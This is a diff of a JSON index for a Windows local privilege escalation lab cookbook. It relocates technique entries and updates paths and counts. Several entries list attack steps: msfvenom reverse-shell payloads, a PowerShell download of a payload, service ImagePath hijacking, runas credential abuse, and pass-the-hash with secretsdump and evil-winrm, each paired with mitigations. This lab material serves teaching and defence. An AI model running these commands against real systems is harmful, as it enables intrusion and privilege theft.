@@ -1,14 +1,14 @@
 {
   "source": "https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook",
-  "root": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook",
-  "imported": "2026-12-14T06:46:30.7241065+00:00",
+  "root": "/root/privTokenCompile/PrivFu-LabKit/cookbook",
+  "imported": "2026-12-14T08:00:32.1211251+00:00",
   "counts": {
     "techniques": 17,
     "documented": 15,
     "setupScripts": 14,
-    "files": 223,
+    "files": 464,
     "images": 164,
-    "binaries": 8,
+    "binaries": 0,
     "issues": 11
   },
   "techniques": [
@@ -55,7 +55,7 @@
         "msiexec /quiet /qn /i nickvourd.msi",
         "msiexec /q /n /uninstall nickvourd.msi"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "answer-files",
@@ -95,86 +95,7 @@
         "echo \"<base64 string>\" | base64 -d",
         "nxc smb <ip> -u <username> -p '<password>' -x whoami"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
-    },
-    {
-      "id": "logon-autostart-registry-run-keys",
-      "name": "Logon Autostart Execution (Registry Run Keys)",
-      "category": "Persistence / Autostart",
-      "severity": "High",
-      "privilege": "Administrator (setup) / user (execution)",
-      "requiresAdmin": true,
-      "restartRequired": true,
-      "documented": true,
-      "note": "Notes/LogonAutostartExecutionRegistryRunKeys.md",
-      "description": "Logon Autostart Execution through Registry Run Keys is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up. \n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Registry Run Keys. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
-      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionRegistryRunKeys.ps1",
-      "fixedScript": "",
-      "setup": [
-        "Create C:\\Program Files\\NickvourdSrv",
-        "Copy Lab-Setup-Binary\\NCV_ADM64.exe into the folder",
-        "Grant BUILTIN\\Users FullControl on the folder",
-        "Create HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\NickvourdSrv = C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe"
-      ],
-      "enumeration": [
-        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-        "SharpUp.exe audit RegistryAutoruns"
-      ],
-      "exploitation": [
-        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
-        "Copy shell.exe to C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe (back up the original first)",
-        "Reboot and log in; verify the reverse shell"
-      ],
-      "mitigation": "Restrict write permissions on autostart folders/keys; remove rogue Run values; monitor Run/RunOnce keys.",
-      "references": [],
-      "noteCodeBlocks": [
-        "mkdir \"C:\\Program Files\\NickvourdSrv\"",
-        "regedit",
-        ".\\LogonAutostartExecutionRegistryRunKeys.ps1",
-        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-        "SharpUp.exe audit RegistryAutoruns",
-        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
-        "reg delete \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"<KeyName>\" /f"
-      ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
-    },
-    {
-      "id": "logon-autostart-startup-folder",
-      "name": "Logon Autostart Execution (Startup Folder)",
-      "category": "Persistence / Autostart",
-      "severity": "High",
-      "privilege": "Administrator (setup) / user (execution)",
-      "requiresAdmin": true,
-      "restartRequired": true,
-      "documented": true,
-      "note": "Notes/LogonAutostartExecutionStartupFolder.md",
-      "description": "Logon Autostart Execution via Startup Folder is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up.\n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Startup Folder. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
-      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionStartupFolder.ps1",
-      "fixedScript": "",
-      "setup": [
-        "Grant BUILTIN\\Users FullControl on C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
-      ],
-      "enumeration": [
-        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
-        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\""
-      ],
-      "exploitation": [
-        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
-        "Copy shell.exe to C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
-        "Reboot and log in; verify the reverse shell"
-      ],
-      "mitigation": "Restrict write permissions on the Startup folder; restore defaults with takeown/icacls; monitor Startup.",
-      "references": [],
-      "noteCodeBlocks": [
-        "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\",
-        ".\\LogonAutostartExecutionStartupFolder.ps1",
-        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
-        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
-        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
-        "takeown /F \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /A /R /D Y",
-        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /reset /T /C /Q"
-      ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "leaked-credentials-github",
@@ -210,7 +131,7 @@
         "git show",
         "nxc smb <ip> -u <username> -p '<password>' -x whoami"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "leaked-credentials-hardcoded",
@@ -253,7 +174,7 @@
         "Remove-Service -Name \"Custom Java Service\"",
         "nxc smb <ip> -u <username> -p '<password>' -x whoami"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "leaked-credentials-powershell-history",
@@ -285,7 +206,86 @@
         "C:\\Users\\<User>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
         "Clear-Content -Path \"C:\\Users\\<User>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\""
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
+    },
+    {
+      "id": "logon-autostart-registry-run-keys",
+      "name": "Logon Autostart Execution (Registry Run Keys)",
+      "category": "Persistence / Autostart",
+      "severity": "High",
+      "privilege": "Administrator (setup) / user (execution)",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/LogonAutostartExecutionRegistryRunKeys.md",
+      "description": "Logon Autostart Execution through Registry Run Keys is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up. \n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Registry Run Keys. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
+      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionRegistryRunKeys.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Create C:\\Program Files\\NickvourdSrv",
+        "Copy Lab-Setup-Binary\\NCV_ADM64.exe into the folder",
+        "Grant BUILTIN\\Users FullControl on the folder",
+        "Create HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\NickvourdSrv = C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe"
+      ],
+      "enumeration": [
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "SharpUp.exe audit RegistryAutoruns"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
+        "Copy shell.exe to C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe (back up the original first)",
+        "Reboot and log in; verify the reverse shell"
+      ],
+      "mitigation": "Restrict write permissions on autostart folders/keys; remove rogue Run values; monitor Run/RunOnce keys.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\NickvourdSrv\"",
+        "regedit",
+        ".\\LogonAutostartExecutionRegistryRunKeys.ps1",
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "SharpUp.exe audit RegistryAutoruns",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
+        "reg delete \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"<KeyName>\" /f"
+      ],
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
+    },
+    {
+      "id": "logon-autostart-startup-folder",
+      "name": "Logon Autostart Execution (Startup Folder)",
+      "category": "Persistence / Autostart",
+      "severity": "High",
+      "privilege": "Administrator (setup) / user (execution)",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/LogonAutostartExecutionStartupFolder.md",
+      "description": "Logon Autostart Execution via Startup Folder is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up.\n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Startup Folder. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
+      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionStartupFolder.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Grant BUILTIN\\Users FullControl on C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
+      ],
+      "enumeration": [
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\""
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
+        "Copy shell.exe to C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
+        "Reboot and log in; verify the reverse shell"
+      ],
+      "mitigation": "Restrict write permissions on the Startup folder; restore defaults with takeown/icacls; monitor Startup.",
+      "references": [],
+      "noteCodeBlocks": [
+        "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\",
+        ".\\LogonAutostartExecutionStartupFolder.ps1",
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
+        "takeown /F \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /A /R /D Y",
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /reset /T /C /Q"
+      ],
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "sebackup-privilege",
@@ -334,7 +334,7 @@
         "impacket-secretsdump -sam sam.hive -system system.hive LOCAL",
         "evil-winrm -i <ip> -u \"Administrator\" -H \"<hash>\""
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "seimpersonate-privilege",
@@ -369,7 +369,7 @@
         "SharpUp.exe audit TokenPrivileges",
         "PrintSpoofer64.exe -i -c cmd"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "stored-credentials-runas",
@@ -404,7 +404,7 @@
         "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
         "runas /savecred /user:WORKGROUP\\Administrator \"C:\\Windows\\Tasks\\nikos.exe\""
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "uac-bypass",
@@ -447,7 +447,7 @@
         "C:\\Windows\\System32\\fodhelper.exe",
         "secpol.msc"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "unquoted-service-path",
@@ -499,7 +499,52 @@
         "sc stop \"Vulnerable Service 1\"",
         "sc start \"Vulnerable Service 1\""
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
+    },
+    {
+      "id": "weak-registry-permissions",
+      "name": "Weak Registry Permissions",
+      "category": "Service / Registry ACL",
+      "severity": "High",
+      "privilege": "Local SYSTEM (via service ImagePath change)",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/WeakRegistryPermissions.md",
+      "description": "Weak registry permissions represent a vulnerability within the Windows registry resulting from misconfigured access controls. This issue involves specific registry keys or entries having permissions that permit unauthorized users to manipulate or access crucial system configurations. This vulnerability can be exploited by attackers who inject malicious code into registry keys, thus obtaining unauthorized privileged access.",
+      "setupScript": "Lab-Setup-Scripts/WeakRegistryPermissions.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run Lab-Setup-Scripts/WeakRegistryPermissions.ps1 (creates C:\\Program Files\\CustomSrv4, copies Service4.exe, installs the service, grants BUILTIN\\Users FullControl on the service registry key)"
+      ],
+      "enumeration": [
+        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
+        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
+        "SharpUp.exe audit ModifiableServiceRegistryKeys"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
+        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
+        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
+        "sc start \"Vulnerable Service 4\""
+      ],
+      "mitigation": "Remove Users FullControl from service registry keys; use deny ACEs where appropriate; audit service registry ACLs.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\CustomSrv4\\\"",
+        "New-Service -Name \"Vulnerable Service 4\" -BinaryPathName \"C:\\Program Files\\CustomSrv4\\Service4.exe\" -DisplayName \"Vuln Service 4\" -Description \"My Custom Vulnerable Service 4\" -StartupType Automatic",
+        "cmd.exe /c 'sc sdset \"Vulnerable Service 4\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;RPWP;;;BU)'",
+        ".\\WeakRegistryPermissions.ps1",
+        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
+        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
+        "SharpUp.exe audit ModifiableServiceRegistryKeys",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
+        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
+        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
+        "sc start \"Vulnerable Service 4\"",
+        "# Define the registry key path\n$regKey = \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"\n\n# Get the current ACL (Access Control List) for the registry key\n$acl = Get-Acl -Path $regKey\n\n# Specify the account and access rights to be removed\n$account = \"BUILTIN\\Users\"\n$accessRights = [System.Security.AccessControl.RegistryRights]::FullControl\n\n# Create a new access rule to remove FullControl\n$accessRule = New-Object System.Security.AccessControl.RegistryAccessRule($account, $accessRights, \"Deny\")\n\n# Remove the access rule from the ACL\n$acl.RemoveAccessRule($accessRule)\n\n# Set the modified ACL back to the registry key\nSet-Acl -Path $regKey -AclObject $acl"
+      ],
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "weak-service-binary-permissions",
@@ -549,7 +594,7 @@
         "sc start \"Vulnerable Service 2\"",
         "icacls \"C:\\Program Files\\CustomSrv2\\Service2.exe\" /remove:g BUILTIN\\Users:(M)"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "weak-service-permissions",
@@ -599,52 +644,7 @@
         "sc start \"Vulnerable Service 3\"",
         "sc sdset \"Vulnerable Service 3\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)"
       ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
-    },
-    {
-      "id": "weak-registry-permissions",
-      "name": "Weak Registry Permissions",
-      "category": "Service / Registry ACL",
-      "severity": "High",
-      "privilege": "Local SYSTEM (via service ImagePath change)",
-      "requiresAdmin": true,
-      "restartRequired": false,
-      "documented": true,
-      "note": "Notes/WeakRegistryPermissions.md",
-      "description": "Weak registry permissions represent a vulnerability within the Windows registry resulting from misconfigured access controls. This issue involves specific registry keys or entries having permissions that permit unauthorized users to manipulate or access crucial system configurations. This vulnerability can be exploited by attackers who inject malicious code into registry keys, thus obtaining unauthorized privileged access.",
-      "setupScript": "Lab-Setup-Scripts/WeakRegistryPermissions.ps1",
-      "fixedScript": "",
-      "setup": [
-        "Run Lab-Setup-Scripts/WeakRegistryPermissions.ps1 (creates C:\\Program Files\\CustomSrv4, copies Service4.exe, installs the service, grants BUILTIN\\Users FullControl on the service registry key)"
-      ],
-      "enumeration": [
-        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
-        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
-        "SharpUp.exe audit ModifiableServiceRegistryKeys"
-      ],
-      "exploitation": [
-        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
-        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
-        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
-        "sc start \"Vulnerable Service 4\""
-      ],
-      "mitigation": "Remove Users FullControl from service registry keys; use deny ACEs where appropriate; audit service registry ACLs.",
-      "references": [],
-      "noteCodeBlocks": [
-        "mkdir \"C:\\Program Files\\CustomSrv4\\\"",
-        "New-Service -Name \"Vulnerable Service 4\" -BinaryPathName \"C:\\Program Files\\CustomSrv4\\Service4.exe\" -DisplayName \"Vuln Service 4\" -Description \"My Custom Vulnerable Service 4\" -StartupType Automatic",
-        "cmd.exe /c 'sc sdset \"Vulnerable Service 4\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;RPWP;;;BU)'",
-        ".\\WeakRegistryPermissions.ps1",
-        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
-        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
-        "SharpUp.exe audit ModifiableServiceRegistryKeys",
-        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
-        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
-        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
-        "sc start \"Vulnerable Service 4\"",
-        "# Define the registry key path\n$regKey = \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"\n\n# Get the current ACL (Access Control List) for the registry key\n$acl = Get-Acl -Path $regKey\n\n# Specify the account and access rights to be removed\n$account = \"BUILTIN\\Users\"\n$accessRights = [System.Security.AccessControl.RegistryRights]::FullControl\n\n# Create a new access rule to remove FullControl\n$accessRule = New-Object System.Security.AccessControl.RegistryAccessRule($account, $accessRights, \"Deny\")\n\n# Remove the access rule from the ACL\n$acl.RemoveAccessRule($accessRule)\n\n# Set the modified ACL back to the registry key\nSet-Acl -Path $regKey -AclObject $acl"
-      ],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "stored-credentials-winlogon",
@@ -673,7 +673,7 @@
       "mitigation": "Remove AutoAdminLogon/DefaultPassword/DefaultUserName; use LAPS or a privileged access workstation; audit auto-logon configuration.",
       "references": [],
       "noteCodeBlocks": [],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook"
     },
     {
       "id": "dll-hijacking",
@@ -694,7 +694,7 @@
       "mitigation": "Manual review required; do not treat image-only screenshots as a complete procedure.",
       "references": [],
       "noteCodeBlocks": [],
-      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook",
+      "sourceRoot": "/root/privTokenCompile/PrivFu-LabKit/cookbook",
       "resources": [
         "Pictures/Dll-Hijacking-Manual-Setup.png",
         "Pictures/Dll-Hijacking-Manual-Setup-2.png"
